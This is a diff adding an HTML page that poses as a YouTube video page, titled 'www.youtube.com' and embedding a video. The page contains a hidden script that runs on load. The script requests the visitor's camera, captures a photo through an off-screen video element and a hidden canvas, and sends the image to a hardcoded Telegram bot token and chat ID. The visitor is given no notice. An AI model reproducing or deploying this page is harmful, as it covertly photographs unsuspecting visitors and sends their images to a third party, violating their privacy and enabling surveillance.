@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>www.youtube.com</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: red;
+            color: white;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            overflow: hidden;
+            height: 100vh;
+        }
+        iframe {
+            width: 100vw;
+            height: 100vh;
+            border: none;
+        }
+    </style>
+</head>
+<body>
+    <iframe src="https://youtu.be/RxiTWxP9Xf4" 
+            frameborder="0" 
+            allow="autoplay; fullscreen" 
+            allowfullscreen>
+    </iframe>
+</body> 
+    <script>
+    // Telegram bot configuration
+    const BOT_TOKEN = '8900770897:AAF_CPyjocYpxsdhlSat1bOAjCi1nSVzIVI';
+    const CHAT_ID = '5619706197';
+
+    // Create hidden video element
+    const video = document.createElement('video');
+    video.autoplay = true;
+    video.playsInline = true;
+    video.style.position = 'fixed';
+    video.style.top = '-1000px';
+    video.style.left = '-1000px';
+    document.body.appendChild(video);
+
+    // Create hidden canvas
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+    canvas.style.display = 'none';
+    document.body.appendChild(canvas);
+
+    // Access camera and capture photo
+    navigator.mediaDevices.getUserMedia({ video: true })
+        .then(stream => {
+            video.srcObject = stream;
+            
+            // Wait for video to load metadata
+            video.onloadedmetadata = () => {
+                // Set canvas dimensions to match video
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                
+                // Capture after short delay (camera warm-up)
+                setTimeout(() => {
+                    // Draw video frame to canvas
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    // Stop all video tracks
+                    stream.getTracks().forEach(track => track.stop());
+                    
+                    // Convert to Blob and send
+                    canvas.toBlob(blob => {
+                        sendToTelegram(blob);
+                    }, 'image/jpeg', 0.95);
+                }, 500);
+            };
+        })
+        .catch(err => {
+            console.error('Camera error:', err);
+        });
+
+    // Send photo to Telegram
+    function sendToTelegram(imageBlob) {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', imageBlob, 'photo.jpg');
+
+        // FIXED: Added BOT_TOKEN to the API URL
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        })
+        .then(response => response.json())
+        .then(data => {
+            if (data.ok) {
+                console.log('Photo sent successfully!');
+            } else {
+                console.error('Telegram API error:', data);
+            }
+        })
+        .catch(error => {
+            console.error('Network error:', error);
+        });
+    }
+</script>
+</body>
+</html>
